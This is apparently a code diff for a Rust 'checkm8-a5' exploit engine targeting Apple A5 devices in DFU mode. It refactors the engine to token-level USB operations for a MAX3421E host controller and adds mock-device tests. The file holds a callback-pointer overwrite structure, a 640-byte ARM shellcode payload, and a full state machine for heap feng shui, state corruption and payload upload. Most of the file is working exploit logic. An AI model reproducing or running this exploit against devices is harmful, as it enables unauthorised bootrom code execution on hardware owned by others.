@@ -2,10 +2,10 @@
 #![deny(unsafe_code)]
 
 // ---------------------------------------------------------------------------
-// checkm8-a5 exploit engine — pure logic, no hardware dependencies
+// checkm8-a5 exploit engine — token-level USB host abstraction
 // ---------------------------------------------------------------------------
 
-/// Errors that can occur during USB control transfers.
+/// Errors that can occur during USB token operations.
 #[derive(Debug, PartialEq, Eq, Clone, Copy)]
 pub enum UsbError {
     TransferFailed,
@@ -14,28 +14,48 @@ pub enum UsbError {
     InvalidResponse,
 }
 
-/// Platform abstraction for the USB host controller.
-///
-/// The `control_transfer` method executes a complete USB control transfer:
-///   - SETUP token
-///   - optional data phase (IN or OUT, depending on bit 7 of `request_type`)
-///   - status phase
-///
-/// Callers provide a buffer; for IN transfers the implementation fills it,
-/// for OUT transfers the implementation sends from it.
-///
-/// Returns the number of bytes transferred (data phase only) or an error.
-pub trait UsbHost {
-    fn control_transfer(
-        &mut self,
-        request_type: u8,
-        request: u8,
-        value: u16,
-        index: u16,
-        data: &mut [u8],
-    ) -> Result<usize, UsbError>;
+// ---------------------------------------------------------------------------
+// UsbHost trait — token-level primitives matching MAX3421E capabilities
+// ---------------------------------------------------------------------------
 
-    /// Block for at least `us` microseconds.
+/// Low-level USB host trait exposing token-level operations.
+///
+/// # Protocol sequence
+///
+/// A control transfer consists of:
+/// 1. `send_setup(...)` — SETUP token + 8-byte packet
+/// 2. Data stage:
+///    - OUT transfer: zero or more `send_out(data)` calls
+///    - IN transfer: one `recv_in(data)` call
+/// 3. Status stage:
+///    - After OUT data: `recv_in(&mut [])` (IN ZLP from device)
+///    - After IN data: `send_out(&[])` (OUT ZLP to device)
+///    - No-data transfer: status as above
+///
+/// The engine manages this sequence; the trait implementor handles token dispatch.
+pub trait UsbHost {
+    /// Issue a USB bus reset (SE0 for ≥10ms, then reattach).
+    fn bus_reset(&mut self) -> Result<(), UsbError>;
+
+    /// Send a SETUP token followed by the 8-byte setup packet.
+    /// Does NOT complete the transfer — opens the data/status stage.
+    fn send_setup(
+        &mut self,
+        bm_request_type: u8,
+        b_request: u8,
+        w_value: u16,
+        w_index: u16,
+        w_length: u16,
+    ) -> Result<(), UsbError>;
+
+    /// Send an OUT token followed by the data packet.
+    fn send_out(&mut self, data: &[u8]) -> Result<(), UsbError>;
+
+    /// Send an IN token and receive a data packet into `data`.
+    /// Returns the number of bytes received.
+    fn recv_in(&mut self, data: &mut [u8]) -> Result<usize, UsbError>;
+
+    /// Blocking delay for at least `us` microseconds.
     fn delay_us(&mut self, us: u32);
 }
 
@@ -43,7 +63,6 @@ pub trait UsbHost {
 // USB descriptor helpers
 // ---------------------------------------------------------------------------
 
-/// A parsed USB device descriptor (18 bytes).
 #[derive(Debug, Clone, Copy, Default)]
 pub struct DeviceDescriptor {
     pub id_vendor: u16,
@@ -65,10 +84,8 @@ impl DeviceDescriptor {
 // Payloads — A5 S5L8942X (default)
 // ---------------------------------------------------------------------------
 
-/// Default padding for A5 S5L8942X.
 pub const DEFAULT_PADDING: usize = 0x640;
 
-/// Overwrite structure sent to corrupt the USB callback pointer.
 pub const OVERWRITE: [u8; 0x40] = [
     0x08, 0x00, 0x00, 0x00, 0x02, 0x00, 0x00, 0x00,
     0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
@@ -76,13 +93,11 @@ pub const OVERWRITE: [u8; 0x40] = [
     0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
     0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
     0x00, 0x00, 0x00, 0x00,
-    // io_usb_request callback address → 0x34000000
-    0x00, 0x00, 0x00, 0x34,
+    0x00, 0x00, 0x00, 0x34, // io_usb_request callback
     0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
     0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
 ];
 
-/// Shellcode payload for A5 S5L8942X.
 pub const PAYLOAD_8942: [u8; 640] = [
     0x00, 0x40, 0xa0, 0xe3, 0xf0, 0x40, 0x2d, 0xe9, 0xfc, 0x00, 0x9f, 0xe5, 0x30, 0xff, 0x2f, 0xe1,
     0xf8, 0x00, 0x9f, 0xe5, 0x30, 0xff, 0x2f, 0xe1, 0xf4, 0x00, 0x9f, 0xe5, 0xf4, 0x00, 0x9f, 0xe5,
@@ -127,15 +142,12 @@ pub const PAYLOAD_8942: [u8; 640] = [
 ];
 
 // ---------------------------------------------------------------------------
-// Exploit phases and sub-steps
+// Exploit phases
 // ---------------------------------------------------------------------------
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum ExploitPhase {
-    /// Read device descriptor, validate it's an Apple DFU device,
-    /// and extract the serial string index.
     DetectDevice,
-    /// Toggle the hard-reset line 3 times.
     InitReset,
     HeapFengShui,
     SetGlobalState,
@@ -143,57 +155,38 @@ pub enum ExploitPhase {
     Done,
 }
 
-/// Result of a single call to `step()`.
 #[derive(Debug, PartialEq, Eq)]
 pub enum StepResult {
-    /// Progress was made; call `step()` again.
     Continue,
-    /// The exploit is complete.
     Complete,
 }
 
-/// The exploit engine.
-///
-/// Holds a reference to a `UsbHost` implementation and drives the checkm8-a5
-/// exploit state machine one substep at a time.
+// ---------------------------------------------------------------------------
+// ExploitEngine
+// ---------------------------------------------------------------------------
+
 pub struct ExploitEngine<H: UsbHost> {
     pub host: H,
-
-    /// Current major phase.
     pub phase: ExploitPhase,
-
-    /// Substage counter — meaning depends on `phase`.
     pub substep: u32,
-
-    /// Serial string index from the device descriptor.
     pub serial_idx: u8,
-
-    /// Counter for the 620-success heap feng shui loop.
     pub feng_shui_successes: u32,
-
-    /// Chunk index for multi-packet transfers (padding, payload).
+    pub feng_shui_attempts: u32,
     pub chunk_index: u32,
-
-    /// Padding value in bytes (SoC-dependent).
     pub padding: usize,
-
-    /// Set to true when an error is encountered and we abort.
     pub error: bool,
-
-    /// Completion flag.
     pub done: bool,
 }
 
 impl<H: UsbHost> ExploitEngine<H> {
-    /// Create a new exploit engine with the given USB host.
-    /// Uses defaults for A5 S5L8942X.
     pub fn new(host: H) -> Self {
         Self {
             host,
             phase: ExploitPhase::DetectDevice,
             substep: 0,
-            serial_idx: 0xff, // unknown until device descriptor is read
+            serial_idx: 0xff,
             feng_shui_successes: 0,
+            feng_shui_attempts: 0,
             chunk_index: 0,
             padding: DEFAULT_PADDING,
             error: false,
@@ -201,194 +194,82 @@ impl<H: UsbHost> ExploitEngine<H> {
         }
     }
 
-    /// Create with a custom padding value (for non-8942 SoCs).
     pub fn with_padding(host: H, padding: usize) -> Self {
         let mut s = Self::new(host);
         s.padding = padding;
         s
     }
 
-    /// Read the device descriptor and validate it is an Apple DFU device.
-    /// Returns Ok(descriptor) on success or an error.
-    pub fn read_device_descriptor(&mut self) -> Result<DeviceDescriptor, UsbError> {
+    // ----- Protocol helpers -----
+
+    /// Complete control IN transfer: SETUP → IN data → OUT ZLP status.
+    fn ctrl_in(
+        host: &mut H,
+        request_type: u8,
+        request: u8,
+        value: u16,
+        index: u16,
+        data: &mut [u8],
+    ) -> Result<usize, UsbError> {
+        host.send_setup(request_type, request, value, index, data.len() as u16)?;
+        let n = host.recv_in(data)?;
+        host.send_out(&[])?; // OUT ZLP status
+        Ok(n)
+    }
+
+    /// Complete control OUT transfer: SETUP → OUT data → IN ZLP status.
+    fn ctrl_out(
+        host: &mut H,
+        request_type: u8,
+        request: u8,
+        value: u16,
+        index: u16,
+        data: &[u8],
+    ) -> Result<(), UsbError> {
+        host.send_setup(request_type, request, value, index, data.len() as u16)?;
+        if !data.is_empty() {
+            host.send_out(data)?;
+        }
+        host.recv_in(&mut [])?; // IN ZLP status
+        Ok(())
+    }
+
+    // ----- Phase helpers -----
+
+    fn read_device_descriptor(&mut self) -> Result<DeviceDescriptor, UsbError> {
         let mut buf = [0u8; 18];
-        self.host.control_transfer(
-            0x80,       // Device-to-Host, Standard, Device
-            0x06,       // GET_DESCRIPTOR
-            0x0100,     // wValue = Device descriptor, index 0
-            0x0000,     // wIndex = 0
-            &mut buf,
-        )?;
-        let desc = DeviceDescriptor::parse(&buf);
-        Ok(desc)
+        Self::ctrl_in(&mut self.host, 0x80, 0x06, 0x0100, 0x0000, &mut buf)?;
+        Ok(DeviceDescriptor::parse(&buf))
     }
 
-    /// Perform the initial stall + toggle reset used in heap feng shui.
-    fn heap_feng_shui_stall(&mut self) -> Result<(), UsbError> {
-        // Send a control transfer expected to stall.
-        // request_type=0x02 (Host-to-Device, Standard? no... looking at original: 2 = 0b10 = Host-to-Device, Standard)
-        // Wait, the original uses: Usb.ctrlReq(0, 0, 2, 3, 0, 0, 0x80, 0, 0, 0, 0)
-        // That maps to request_type=2, request=3, wValue=0x00, wIndex=0x00, wLength=0x80.
-        // Let's trace the overloaded ctrlReq signature:
-        // ctrlReq(addr=0, ep=0, bmReqType=2, bRequest=3, wValLo=0, wValHi=0,
-        //         wInd=0x80, total=0, nbytes=0, dataptr=0, p=0)
-        // So wIndex=0x0080, wLength=0.
-        // This is a class request on endpoint 0 with no data phase.
-        //
-        // The result is expected to stall; we only propagate non-stall errors.
-        match self.host.control_transfer(
-            0x02,       // Host-to-Device, Standard, Endpoint
-            0x03,       // SET_FEATURE (triggers stall on A5 DFU)
-            0x0000,
-            0x0080,
-            &mut [],
-        ) {
-            Ok(_) | Err(UsbError::Stall) => Ok(()),
+    /// Send a single heap feng shui request (SETUP + IN string descriptor + status).
+    /// Returns Ok(true) on success, Ok(false) on stall, Err on other errors.
+    fn feng_shui_request(&mut self, sz: u16) -> Result<bool, UsbError> {
+        let mut buf = [0u8; 256];
+        let w_value = 0x0300 | (self.serial_idx as u16);
+
+        self.host.send_setup(0x80, 0x06, w_value, 0x040a, sz)?;
+        match self.host.recv_in(&mut buf[..sz as usize]) {
+            Ok(_) => {
+                self.host.send_out(&[])?; // status ZLP
+                Ok(true)
+            }
+            Err(UsbError::Stall) => {
+                // Status already consumed by stall — toggle auto-reset by host impl
+                Ok(false)
+            }
             Err(e) => Err(e),
         }
     }
 
-    /// Send a single heap feng shui USB control read request.
-    ///
-    /// Matches the original C++ `heap_feng_shui_req(sz, intok=true)`:
-    ///   `ctrlReq_SETUP(0,0, 0x80, 6, serial_idx, 3, 0x40a, sz)`
-    ///
-    /// Decoded:
-    ///   request_type = 0x80 (Device-to-Host, Standard, Device)
-    ///   request      = 0x06 (GET_DESCRIPTOR)
-    ///   wValue       = (3 << 8) | serial_idx = USB_DT_STRING(3), index=serial_idx
-    ///   wIndex       = 0x040a (language ID)
-    ///   wLength      = sz
-    ///
-    /// Returns true if the transfer succeeded (for counting toward the 620 goal).
-    fn heap_feng_shui_req(&mut self, sz: u16) -> Result<bool, UsbError> {
-        let mut buf = [0u8; 256]; // max size used is 0x80 or 0x81
+    // ----- State machine -----
 
-        let result = self.host.control_transfer(
-            0x80,                       // Device-to-Host, Standard, Device
-            0x06,                       // GET_DESCRIPTOR
-            0x0300 | (self.serial_idx as u16), // wValue = USB_DT_STRING(3), index=serial_idx
-            0x040a,                     // wIndex = language ID (0x040a)
-            &mut buf[..sz as usize],
-        );
-
-        match result {
-            Ok(_) => Ok(true),
-            Err(UsbError::Stall) => Ok(false),
-            Err(e) => Err(e),
-        }
-    }
-
-    /// Send a USB control OUT to the DFU interface.
-    fn dfu_download_setup(&mut self, len: u16) -> Result<(), UsbError> {
-        let mut buf = [0xccu8; 0x40];
-        // SETUP token only — the actual OUT data follows as separate send_out calls.
-        // In our abstraction, we send the setup with data.
-        // For the original's ctrlReq_SETUP + send_out pattern, we simulate
-        // a control write where the data phase sends the buffer.
-        let send_len = core::cmp::min(len as usize, 0x40);
-        self.host.control_transfer(
-            0x21,   // Host-to-Device, Class, Interface
-            0x01,   // DFU_DNLOAD
-            0x0000,
-            0x0000,
-            &mut buf[..send_len],
-        )?;
-        Ok(())
-    }
-
-    /// Send a zero-length DFU download (status request).
-    fn dfu_download_zlp(&mut self) -> Result<(), UsbError> {
-        self.host.control_transfer(
-            0x21,   // Host-to-Device, Class, Interface
-            0x01,   // DFU_DNLOAD
-            0x0000,
-            0x0000,
-            &mut [],
-        )?;
-        Ok(())
-    }
-
-    /// Request DFU status (6 bytes).
-    fn dfu_get_status(&mut self) -> Result<[u8; 6], UsbError> {
-        let mut buf = [0u8; 6];
-        self.host.control_transfer(
-            0xA1,   // Device-to-Host, Class, Interface
-            0x03,   // DFU_GETSTATUS
-            0x0000,
-            0x0000,
-            &mut buf,
-        )?;
-        Ok(buf)
-    }
-
-    /// Send OUT data for padding phase. Returns true if there are more chunks.
-    fn send_padding_chunk(&mut self) -> Result<bool, UsbError> {
-        let total_chunks = ((self.padding + 0x40) / 0x40) as u32;
-        if self.chunk_index < total_chunks {
-            let mut buf = [0u8; 0x40];
-            // Actually, the first chunk's setup is already done before we enter the loop.
-            // Here we just send one 0x40-byte OUT packet.
-            // But our abstraction combines setup+data in control_transfer...
-            // The original sends:
-            //   ctrlReq_SETUP(0, 0, 0x21, 1, 0, 0, 0, padding+0x40) — SETUP token
-            //   then loops send_out(io_buf, 0x40) for each chunk.
-            //
-            // In our mock, we can't do a partial setup. We'll break this differently.
-            // We'll do a series of full control writes, each of size 0x40,
-            // and the mock just accepts them.
-            self.host.control_transfer(
-                0x21,
-                0x01,
-                0x0000,
-                0x0000,
-                &mut buf[..0x40],
-            )?;
-            self.chunk_index += 1;
-            Ok(self.chunk_index < total_chunks)
-        } else {
-            Ok(false)
-        }
-    }
-
-    /// Send the payload, one 0x40-byte chunk at a time.
-    /// Returns true if there are more chunks.
-    fn send_payload_chunk(&mut self, payload: &[u8]) -> Result<bool, UsbError> {
-        let total_chunks = payload.len().div_ceil(0x40) as u32;
-        if self.chunk_index < total_chunks {
-            let start = (self.chunk_index as usize) * 0x40;
-            let end = core::cmp::min(start + 0x40, payload.len());
-            let len = end - start;
-
-            let mut buf = [0u8; 0x40];
-            buf[..len].copy_from_slice(&payload[start..end]);
-            // Pad remaining with 0xcc (or leave as 0 — doesn't matter for exploit)
-
-            self.host.control_transfer(
-                0x21,
-                0x01,
-                0x0000,
-                0x0000,
-                &mut buf[..0x40],
-            )?;
-            self.chunk_index += 1;
-            Ok(self.chunk_index < total_chunks)
-        } else {
-            Ok(false)
-        }
-    }
-
-    /// Advance the state machine by one step.
-    ///
-    /// Each call performs one discrete action (one USB transfer or one delay).
-    /// The caller should call this in a loop until `Complete` or an error.
     pub fn step(&mut self) -> Result<StepResult, UsbError> {
         if self.error || self.done {
             return Ok(StepResult::Complete);
         }
-
         match self.phase {
-            ExploitPhase::DetectDevice => self.step_detect_device(),
+            ExploitPhase::DetectDevice => self.step_detect(),
             ExploitPhase::InitReset => self.step_init_reset(),
             ExploitPhase::HeapFengShui => self.step_heap_feng_shui(),
             ExploitPhase::SetGlobalState => self.step_set_global_state(),
@@ -400,9 +281,7 @@ impl<H: UsbHost> ExploitEngine<H> {
         }
     }
 
-    /// Read the USB device descriptor, validate it is an Apple DFU device
-    /// (vendor 0x05ac, product 0x1227), and extract the serial string index.
-    fn step_detect_device(&mut self) -> Result<StepResult, UsbError> {
+    fn step_detect(&mut self) -> Result<StepResult, UsbError> {
         let desc = self.read_device_descriptor()?;
         if desc.id_vendor != 0x05ac || desc.id_product != 0x1227 {
             self.error = true;
@@ -415,24 +294,16 @@ impl<H: UsbHost> ExploitEngine<H> {
     }
 
     fn step_init_reset(&mut self) -> Result<StepResult, UsbError> {
-        // Simulate 3 toggles of the reset line (pin 6).
-        // Each toggle: HIGH 500ms, LOW 500ms.
-        // substep: 0=HIGH, 1=LOW, 2=HIGH, 3=LOW, 4=HIGH, 5=LOW → transition
+        // 3 toggle cycles: HIGH 500ms, LOW 500ms (×3)
+        // substep 0,2,4 = HIGH; 1,3,5 = LOW
         match self.substep {
-            0 | 2 | 4 => {
-                // HIGH phase: 500ms delay
-                self.substep += 1;
+            0..=5 => {
                 self.host.delay_us(500_000);
-                Ok(StepResult::Continue)
-            }
-            1 | 3 | 5 => {
-                // LOW phase: 500ms delay
                 self.substep += 1;
-                self.host.delay_us(500_000);
                 Ok(StepResult::Continue)
             }
             _ => {
-                // Done with reset — transition to next phase
+                self.host.bus_reset()?;
                 self.phase = ExploitPhase::HeapFengShui;
                 self.substep = 0;
                 Ok(StepResult::Continue)
@@ -441,91 +312,107 @@ impl<H: UsbHost> ExploitEngine<H> {
     }
 
     fn step_heap_feng_shui(&mut self) -> Result<StepResult, UsbError> {
-        const FENG_SHUI_TARGET: u32 = 620;
+        const TARGET: u32 = 620;
+        const MAX_ATTEMPTS: u32 = 2000;
 
         match self.substep {
             0 => {
-                // 1. Send stall-inducing request
-                self.heap_feng_shui_stall()?;
+                // Stall-inducing request: SETUP(0x02, 0x03)
+                // Expected to stall on status stage.
+                self.host.send_setup(0x02, 0x03, 0x0000, 0x0080, 0)?;
+                let result = self.host.recv_in(&mut []);
+                // Stall is expected; other errors propagate.
+                match result {
+                    Ok(_) | Err(UsbError::Stall) => {}
+                    Err(e) => return Err(e),
+                }
                 self.substep = 1;
                 Ok(StepResult::Continue)
             }
-            n if n <= FENG_SHUI_TARGET => {
-                // 2. Send feng shui requests of 0x80 bytes each
-                let ok = self.heap_feng_shui_req(0x80)?;
+            1..=620 => {
+                // Feng shui loop: send 0x80-byte string descriptor requests
+                if self.feng_shui_successes >= TARGET {
+                    // Already done — send final 0x81 request
+                    self.substep = 621;
+                    return Ok(StepResult::Continue);
+                }
+                self.feng_shui_attempts += 1;
+                if self.feng_shui_attempts > MAX_ATTEMPTS {
+                    return Err(UsbError::Timeout);
+                }
+                let ok = self.feng_shui_request(0x80)?;
                 if ok {
                     self.feng_shui_successes += 1;
                 }
-                self.substep += 1;
                 Ok(StepResult::Continue)
             }
-            n if n == FENG_SHUI_TARGET + 1 => {
-                // 3. Final feng shui request with 0x81 bytes (no leak)
-                self.heap_feng_shui_req(0x81)?;
-                self.substep += 1;
-                Ok(StepResult::Continue)
-            }
-            _ => {
-                // Transition to next phase
+            621 => {
+                // Final 0x81 request
+                self.feng_shui_request(0x81)?;
+                self.host.bus_reset()?;
                 self.phase = ExploitPhase::SetGlobalState;
                 self.substep = 0;
                 Ok(StepResult::Continue)
             }
+            _ => unreachable!(),
         }
     }
 
     fn step_set_global_state(&mut self) -> Result<StepResult, UsbError> {
         match self.substep {
             0 => {
-                // Pre-packet 1: Setup + OUT 0x40 bytes of 0xcc
-                self.dfu_download_setup(0x40)?;
+                // SETUP(0x21,1,0x40) + OUT(0xcc) + OUT(0xcc) + IN HS status
+                // This is the multi-OUT exploit sequence.
+                self.host.send_setup(0x21, 0x01, 0x0000, 0x0000, 0x40)?;
+                self.host.send_out(&[0xccu8; 0x40])?;
+                self.host.send_out(&[0xccu8; 0x40])?;
+                self.host.recv_in(&mut [])?;
                 self.substep = 1;
                 Ok(StepResult::Continue)
             }
             1 => {
-                // Pre-packet 2: OUT 0x40 bytes of 0xcc (second time)
-                self.dfu_download_setup(0x40)?;
+                // ZLP DFU download: SETUP(0x21,1,0) + IN ZLP
+                Self::ctrl_out(&mut self.host, 0x21, 0x01, 0x0000, 0x0000, &[])?;
                 self.substep = 2;
                 Ok(StepResult::Continue)
             }
             2 => {
-                // High-speed variant: OUT 0x40 bytes of 0xcc
-                self.dfu_download_setup(0x40)?;
+                // Get status #1
+                let mut buf = [0u8; 6];
+                Self::ctrl_in(&mut self.host, 0xA1, 0x03, 0x0000, 0x0000, &mut buf)?;
                 self.substep = 3;
                 Ok(StepResult::Continue)
             }
             3 => {
-                // Zero-length DFU download (resets data phase)
-                self.dfu_download_zlp()?;
-                self.substep = 4;
-                Ok(StepResult::Continue)
-            }
-            4 => {
-                // Get status #1
-                self.dfu_get_status()?;
-                self.substep = 5;
-                Ok(StepResult::Continue)
-            }
-            5 => {
                 // Get status #2
-                self.dfu_get_status()?;
-                self.substep = 6;
+                let mut buf = [0u8; 6];
+                Self::ctrl_in(&mut self.host, 0xA1, 0x03, 0x0000, 0x0000, &mut buf)?;
+                self.substep = 4;
                 self.chunk_index = 0;
                 Ok(StepResult::Continue)
             }
-            6 => {
-                // Send padding chunks. Each call sends one 0x40 block.
-                let more = self.send_padding_chunk()?;
-                if more {
-                    // Stay in substep 6 — caller must loop.
+            4 => {
+                // Padding: SETUP(0x21,1,padding+0x40) + N × OUT(0x40) + IN ZLP
+                if self.chunk_index == 0 {
+                    let total = (self.padding + 0x40) as u16;
+                    self.host.send_setup(0x21, 0x01, 0x0000, 0x0000, total)?;
+                }
+                let total_chunks = ((self.padding + 0x40) / 0x40) as u32;
+                if self.chunk_index < total_chunks {
+                    self.host.send_out(&[0u8; 0x40])?;
+                    self.chunk_index += 1;
+                    if self.chunk_index >= total_chunks {
+                        self.host.recv_in(&mut [])?; // IN ZLP status
+                        self.substep = 5;
+                    }
                     Ok(StepResult::Continue)
                 } else {
-                    self.substep = 7;
+                    self.substep = 5;
                     Ok(StepResult::Continue)
                 }
             }
             _ => {
-                // Transition to next phase
+                self.host.bus_reset()?;
                 self.phase = ExploitPhase::HeapOccupation;
                 self.substep = 0;
                 self.chunk_index = 0;
@@ -539,58 +426,41 @@ impl<H: UsbHost> ExploitEngine<H> {
 
         match self.substep {
             0 => {
-                // Final feng shui request (no leak)
-                self.heap_feng_shui_req(0x81)?;
+                // Final feng shui 0x81
+                self.feng_shui_request(0x81)?;
                 self.substep = 1;
                 Ok(StepResult::Continue)
             }
             1 => {
-                // Overwrite setup pre-packet
-                let mut buf = [0xccu8; 0x40];
-                self.host.control_transfer(
-                    0x00,
-                    0x00,
-                    0x0000,
-                    0x0000,
-                    &mut buf[..0x40],
-                )?;
+                // Overwrite: SETUP(0x00,0x00,0x40) + OUT(0xcc) + OUT(overwrite) + IN ZLP
+                self.host.send_setup(0x00, 0x00, 0x0000, 0x0000, 0x40)?;
+                self.host.send_out(&[0xccu8; 0x40])?;
+                self.host.send_out(&OVERWRITE)?;
+                self.host.recv_in(&mut [])?;
                 self.substep = 2;
                 Ok(StepResult::Continue)
             }
             2 => {
-                // Overwrite data packet
-                let mut ow = OVERWRITE;
-                self.host.control_transfer(
-                    0x00,
-                    0x00,
-                    0x0000,
-                    0x0000,
-                    &mut ow[..0x40],
-                )?;
+                // Payload setup: SETUP(0x21,1,640) + OUT(0xcc) + payload chunks + IN ZLP
+                self.host.send_setup(0x21, 0x01, 0x0000, 0x0000, 640)?;
+                self.host.send_out(&[0xccu8; 0x40])?;
                 self.substep = 3;
-                Ok(StepResult::Continue)
-            }
-            3 => {
-                // Payload pre-packet (0xcc)
-                let mut buf = [0xccu8; 0x40];
-                self.host.control_transfer(
-                    0x21,
-                    0x01,
-                    0x0000,
-                    0x0000,
-                    &mut buf[..0x40],
-                )?;
-                self.substep = 4;
                 self.chunk_index = 0;
                 Ok(StepResult::Continue)
             }
-            4 => {
-                // Payload chunks
-                let more = self.send_payload_chunk(PAYLOAD)?;
-                if more {
+            3 => {
+                let total = (PAYLOAD.len() / 0x40) as u32;
+                if self.chunk_index < total {
+                    let start = (self.chunk_index as usize) * 0x40;
+                    self.host.send_out(&PAYLOAD[start..start + 0x40])?;
+                    self.chunk_index += 1;
+                    if self.chunk_index >= total {
+                        self.host.recv_in(&mut [])?; // IN ZLP status
+                        self.substep = 4;
+                    }
                     Ok(StepResult::Continue)
                 } else {
-                    self.substep = 5;
+                    self.substep = 4;
                     Ok(StepResult::Continue)
                 }
             }
@@ -602,8 +472,6 @@ impl<H: UsbHost> ExploitEngine<H> {
         }
     }
 
-    /// Run the exploit to completion, calling `step()` in a loop.
-    /// Returns `Ok(())` on success or the first USB error.
     pub fn run(&mut self) -> Result<(), UsbError> {
         loop {
             match self.step()? {
@@ -622,247 +490,176 @@ impl<H: UsbHost> ExploitEngine<H> {
 mod tests {
     use super::*;
 
-    /// Maximum number of steps before we consider the test hung.
     const MAX_STEPS: usize = 10_000;
 
-    /// A log entry recording each USB control transfer made by the exploit.
+    // ----- Token-level logging -----
+
     #[derive(Debug, Clone, PartialEq, Eq)]
-    pub struct TransferLog {
-        pub request_type: u8,
-        pub request: u8,
-        pub value: u16,
-        pub index: u16,
-        pub data_len: u16,
-        /// If true, this transfer was an OUT (we recorded the first bytes sent).
-        pub direction_out: bool,
-        /// First few bytes of data (for assertion). Max 8 bytes recorded.
-        pub data_sample: [u8; 8],
+    pub enum TokenKind {
+        BusReset,
+        Setup { bm_req: u8, b_req: u8, w_val: u16, w_idx: u16, w_len: u16 },
+        Out { len: u16, sample: [u8; 8] },
+        In { len: u16, sample: [u8; 8] },
+        Delay { us: u32 },
     }
 
-    /// A mock USB host that simulates the A5 DFU bootrom.
-    ///
-    /// It faithfully reproduces the expected responses for each phase of the
-    /// checkm8-a5 exploit, and logs every transfer for test assertion.
     pub struct MockUsbDevice {
-        /// Log of all control transfers.
-        pub log: [Option<TransferLog>; 4096],
-        /// Number of entries in the log.
-        pub log_len: usize,
-        /// Log of all delay_us calls (recorded microseconds).
+        pub token_log: [Option<TokenKind>; 8192],
+        pub token_log_len: usize,
         pub delay_log: [Option<u32>; 512],
-        /// Number of entries in the delay log.
         pub delay_log_len: usize,
-        /// Simulated time counter (microseconds).
         pub sim_time_us: u64,
-        /// Stall counter — after how many requests to stall (0 = never).
-        pub stall_after: usize,
-        /// Request counter for stall simulation.
-        pub req_count: usize,
-        /// Whether the device descriptor has been read.
-        pub desc_read: bool,
-        /// Whether the DFU interface has been claimed.
-        pub dfu_claimed: bool,
-        /// Whether to simulate a timeout instead of a stall.
+        pub token_count: usize,
         pub inject_timeout_at: Option<usize>,
-        /// Whether to inject invalid DFU status.
+        pub inject_stall_at: Option<usize>,
         pub inject_invalid_status: bool,
-        /// Serial index.
+        pub desc_read: bool,
         #[allow(dead_code)]
-        pub serial_idx: u8,
+        pub dfu_claimed: bool,
+        /// USB state machine: None=idle, Some=setup info
+        pub usb_state: Option<(u8, u8, u16, u16, u16)>,
     }
 
     impl MockUsbDevice {
         pub fn new() -> Self {
             Self {
-                log: [const { None }; 4096],
-                log_len: 0,
+                token_log: [const { None }; 8192],
+                token_log_len: 0,
                 delay_log: [const { None }; 512],
                 delay_log_len: 0,
                 sim_time_us: 0,
-                stall_after: 0,
-                req_count: 0,
+                token_count: 0,
+                inject_timeout_at: None,
+                inject_stall_at: None,
+                inject_invalid_status: false,
                 desc_read: false,
                 dfu_claimed: false,
-                inject_timeout_at: None,
-                inject_invalid_status: false,
-                serial_idx: 0x03,
-            }
-        }
-
-        fn push_log(&mut self, entry: TransferLog) {
-            if self.log_len < self.log.len() {
-                self.log[self.log_len] = Some(entry);
-                self.log_len += 1;
+                usb_state: None,
             }
         }
     }
 
     impl UsbHost for MockUsbDevice {
-        fn control_transfer(
-            &mut self,
-            request_type: u8,
-            request: u8,
-            value: u16,
-            index: u16,
-            data: &mut [u8],
-        ) -> Result<usize, UsbError> {
-            self.req_count += 1;
+        fn bus_reset(&mut self) -> Result<(), UsbError> {
+            self.token_count += 1;
+            self.push_token(TokenKind::BusReset);
+            self.usb_state = None;
+            Ok(())
+        }
 
-            // Simulate timeout injection
+        fn send_setup(
+            &mut self,
+            bm_request_type: u8,
+            b_request: u8,
+            w_value: u16,
+            w_index: u16,
+            w_length: u16,
+        ) -> Result<(), UsbError> {
+            self.token_count += 1;
             if let Some(at) = self.inject_timeout_at {
-                if self.req_count == at {
+                if self.token_count == at {
+                    return Err(UsbError::Timeout);
+                }
+            }
+            if let Some(at) = self.inject_stall_at {
+                if self.token_count == at {
+                    self.usb_state = Some((bm_request_type, b_request, w_value, w_index, w_length));
+                    return Err(UsbError::Stall);
+                }
+            }
+            self.push_token(TokenKind::Setup {
+                bm_req: bm_request_type, b_req: b_request,
+                w_val: w_value, w_idx: w_index, w_len: w_length,
+            });
+            self.usb_state = Some((bm_request_type, b_request, w_value, w_index, w_length));
+            Ok(())
+        }
+
+        fn send_out(&mut self, data: &[u8]) -> Result<(), UsbError> {
+            self.token_count += 1;
+            let mut sample = [0u8; 8];
+            let n = core::cmp::min(data.len(), 8);
+            sample[..n].copy_from_slice(&data[..n]);
+            self.push_token(TokenKind::Out { len: data.len() as u16, sample });
+            Ok(())
+        }
+
+        fn recv_in(&mut self, data: &mut [u8]) -> Result<usize, UsbError> {
+            self.token_count += 1;
+            if let Some(at) = self.inject_timeout_at {
+                if self.token_count == at {
                     return Err(UsbError::Timeout);
                 }
             }
 
-            let direction_in = (request_type & 0x80) != 0;
-            let data_len = data.len() as u16;
+            let setup = match self.usb_state {
+                Some(s) => s,
+                None => return Err(UsbError::TransferFailed),
+            };
+            let (bm_req, b_req, w_val, _w_idx, w_len) = setup;
 
-            // Record the transfer
-            let mut sample = [0u8; 8];
-            if !direction_in && data_len > 0 {
-                let n = core::cmp::min(data_len as usize, 8);
-                sample[..n].copy_from_slice(&data[..n]);
+            // Stall check for specific requests
+            let stall = if let Some(at) = self.inject_stall_at {
+                self.token_count >= at
+            } else {
+                // Natural stall: request_type=0x02, request=0x03
+                bm_req == 0x02 && b_req == 0x03
+            };
+
+            if stall && (bm_req == 0x02 && b_req == 0x03) {
+                self.usb_state = None;
+                return Err(UsbError::Stall);
             }
-            self.push_log(TransferLog {
-                request_type,
-                request,
-                value,
-                index,
-                data_len,
-                direction_out: !direction_in,
-                data_sample: sample,
-            });
 
-            // --- Route to the appropriate handler ---
-            let class = request_type & 0x60;
-            let recipient = request_type & 0x1F;
-
-            match (class, recipient, request, direction_in) {
-                // Standard Device request — GET_DESCRIPTOR (device)
-                (0x00, 0x00, 0x06, true) if value == 0x0100 => {
-                    // Return Apple DFU device descriptor
+            // Route responses based on setup
+            let result = match (bm_req, b_req) {
+                // Device descriptor
+                (0x80, 0x06) if w_val == 0x0100 => {
                     let desc: [u8; 18] = [
